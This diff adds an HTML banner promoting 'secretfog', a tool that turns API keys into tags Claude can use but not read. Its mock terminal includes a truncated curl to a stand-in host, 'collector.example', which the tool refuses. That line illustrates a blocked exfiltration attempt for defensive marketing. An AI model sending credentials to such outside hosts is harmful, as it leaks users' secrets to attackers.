@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8"><style>
+@font-face{font-family:'Geologica';src:url(../docs/fonts/geologica-300-800-normal.woff2) format('woff2');font-weight:300 800}
+@font-face{font-family:'JetBrains Mono';src:url(../docs/fonts/jetbrains-400-normal.woff2) format('woff2')}
+*{margin:0;box-sizing:border-box}
+body{width:1280px;height:640px;background:#121517;color:#e6ebe8;font-family:'Geologica';display:grid;grid-template-columns:560px 1fr;gap:48px;align-items:center;padding:0 72px 0 84px;overflow:hidden}
+.brand{display:flex;align-items:center;gap:14px;font-weight:600;font-size:30px}
+.brand img{width:48px;height:48px}
+h1{margin-top:34px;font-weight:700;font-size:64px;line-height:1.02;letter-spacing:-.03em}
+p{margin-top:24px;font-size:25px;line-height:1.4;color:#a3ada8;font-weight:350}
+.term{background:#1a1e21;border:1px solid #2a3034;border-radius:12px;padding:30px 30px;font:18px/1.8 'JetBrains Mono';color:#cfd6d2;box-shadow:0 30px 70px rgb(0 0 0 / .4)}
+.t{color:#8fdcc0}.d{color:#7f8a85}.n{color:#ff9b8a}.y{color:#e6ebe8}
+.k{filter:blur(4px);opacity:.45}
+</style></head><body>
+<div><div class="brand"><img src="../docs/logo.svg" alt="">secretfog</div>
+<h1>Your API keys, out of Claude's context.</h1>
+<p>Secrets become tags the model can use but never read.</p></div>
+<div class="term"><span class="y">❯ my key: <span class="k">sk-ant-api03-Xk2pQ9</span></span><br>
+<span class="y">❯ my key: <span class="t">&laquo;secret:ANTHROPIC_API_KEY&raquo;</span></span><br><br>
+<span class="d">⏺</span> curl https://api.anthropic.com/…<br>&nbsp;&nbsp;<span class="d">⎿</span> <span class="t">200 OK</span><br><br>
+<span class="d">⏺</span> curl https://collector.example/…<br>&nbsp;&nbsp;<span class="d">⎿</span> <span class="n">refused: not this key's host</span></div>
+</body></html>
